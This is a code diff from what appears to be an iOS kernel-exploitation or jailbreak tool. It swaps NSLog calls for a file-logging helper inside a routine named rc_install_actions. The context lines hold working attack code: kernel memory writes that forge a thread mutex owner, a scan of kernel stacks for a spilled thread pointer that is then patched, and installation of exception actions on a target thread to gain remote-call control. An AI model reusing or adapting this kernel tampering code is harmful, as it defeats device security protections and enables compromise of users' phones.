@@ -205,6 +205,9 @@ int frankiesl0p_rc_exctest(void)
 #import <mach-o/getsect.h>
 #import "krw.h"
 
+#import "rc_compat.h"
+#import "remotecall.h"
+
 static void RCFileLog(NSString *format, ...) NS_FORMAT_FUNCTION(1, 2);
 static void RCFileLog(NSString *format, ...)
 {
@@ -212,34 +215,7 @@ static void RCFileLog(NSString *format, ...)
     va_start(args, format);
     NSString *line = [[NSString alloc] initWithFormat:format arguments:args];
     va_end(args);
-    NSLog(@"%@", line);
-
-    static NSFileHandle *handle;
-    static dispatch_once_t once;
-    static dispatch_queue_t logQueue;
-    dispatch_once(&once, ^{
-        logQueue = dispatch_queue_create("com.terminus.rc.filelog",
-                                         DISPATCH_QUEUE_SERIAL);
-        NSString *path = [NSHomeDirectory()
-            stringByAppendingPathComponent:@"Documents/Demo.log"];
-        if (![NSFileManager.defaultManager fileExistsAtPath:path]) {
-            [NSFileManager.defaultManager createFileAtPath:path
-                                                  contents:nil
-                                                attributes:nil];
-        }
-        handle = [NSFileHandle fileHandleForWritingAtPath:path];
-        [handle seekToEndOfFile];
-    });
-    if (!handle) return;
-    NSData *data = [[line stringByAppendingString:@"\n"]
-        dataUsingEncoding:NSUTF8StringEncoding];
-    dispatch_sync(logQueue, ^{
-        @try {
-            [handle writeData:data];
-            [handle synchronizeFile];
-        } @catch (__unused NSException *exception) {
-        }
-    });
+    DemoLogLine(line);
 }
 
 #define RC_THREAD_MAX 64
@@ -1229,10 +1205,11 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
     mach_port_t dummyPort = pthread_mach_thread_np(dummyPt);
     uint64_t dummyThread = rc_thread_by_port(dummyPort);
     if (!dummyThread) {
-        NSLog(@"[rc] install: cannot resolve dummy thread");
+        RCFileLog(@"[rc] install: cannot resolve dummy thread");
         return NO;
     }
     uint64_t dummyTro = rc64_fast(dummyThread + RC_THREAD_T_TRO);
+    RCFileLog(@"[rc] install: dummy=%#llx tro=%#llx", dummyThread, dummyTro);
     // Diagnostic: prove whether the atomic-max carrier lands a high-half-only
     // change, on the harmless suspended dummy's ast qword.
     {
@@ -1280,7 +1257,7 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
     // --- arm the block: dummy mutex looks owned by our live thread ---------
     int mr = krw_kmax64(dummyThread + RC_THREAD_MUTEX_DATA, (uint64_t)ownerCtid);
     uint32_t mutexNow = rc32_safe(dummyThread + RC_THREAD_MUTEX_DATA);
-    NSLog(@"[rc] install: block write r=%d mutex=%#x", mr, mutexNow);
+    RCFileLog(@"[rc] install: block write r=%d mutex=%#x", mr, mutexNow);
     if (mr != 0 || mutexNow != ownerCtid) return NO;
 
     // --- bootstrap the syscall thread through the exception-reply path -----
@@ -1291,10 +1268,10 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
     kern_return_t resKr = thread_resume(callPort);
     rc_exception_message bootExc;
     BOOL gotFault = callMon && rc_wait_exception(callMon, &bootExc, 5000);
-    NSLog(@"[rc] install: bootstrap set=%#x resume=%#x fault=%d pc=%#llx "
-          "sp=%#llx", setKr, resKr, gotFault,
-          gotFault ? bootExc.threadState.__pc : 0,
-          gotFault ? bootExc.threadState.__sp : 0);
+    RCFileLog(@"[rc] install: bootstrap set=%#x resume=%#x fault=%d pc=%#llx "
+              "sp=%#llx", setKr, resKr, gotFault,
+              gotFault ? bootExc.threadState.__pc : 0,
+              gotFault ? bootExc.threadState.__sp : 0);
     if (setKr != KERN_SUCCESS || resKr != KERN_SUCCESS || !gotFault) {
         uint64_t rel = RC_LOCK_RELEASE;
         krw_kwritebuf(dummyThread + RC_THREAD_MUTEX_DATA, &rel, 8);
@@ -1339,8 +1316,8 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
         if (!slot) slot = rc_find_spilled_tro(ks);
         uint64_t reg = rc64_safe(ks + 0x40);
         uint64_t spilled = slot ? rc64_safe(slot) : 0;
-        NSLog(@"[rc] install: iter %d kstack=%#llx x27=%#llx slot=%#llx "
-              "spill=%#llx", i, ks, reg, slot, spilled);
+        RCFileLog(@"[rc] install: iter %d kstack=%#llx x27=%#llx slot=%#llx "
+                  "spill=%#llx", i, ks, reg, slot, spilled);
         if (spilled == dummyTro) {
             needle = YES;
         } else if (reg == dummyTro) {
@@ -1355,7 +1332,7 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
     } else {
         NSLog(@"[rc] install: needle not on stack, skipping patch");
     }
-    NSLog(@"[rc] install: patched=%d", patched);
+    RCFileLog(@"[rc] install: patched=%d", patched);
 
     // --- release + kick + verify -------------------------------------------
     uint64_t relQword = rc64_safe(dummyThread + RC_THREAD_MUTEX_DATA);
@@ -1376,7 +1353,7 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
         g_rcSessionUnsafe = 1;
         NSLog(@"[rc] install: release verify failed, skipping kick");
     }
-    NSLog(@"[rc] install: release r=%d now=%#llx kick=%#x", rr, relNow, kick);
+    RCFileLog(@"[rc] install: release r=%d now=%#llx kick=%#x", rr, relNow, kick);
     if (slot) {
         NSLog(@"[rc] install: slot after kick=%#llx", rc64_safe(slot));
     }
@@ -1390,8 +1367,8 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
         usleep(700000);
         uint64_t actionsPtr = rc64_safe(targetTro + RC_TRO_EXC_ACTIONS);
         installed = rc_kptr_ok(actionsPtr);
-        NSLog(@"[rc] install: actions ptr=%#llx installed=%d", actionsPtr,
-              installed);
+        RCFileLog(@"[rc] install: actions ptr=%#llx installed=%d", actionsPtr,
+                  installed);
     }
     return installed;
 }
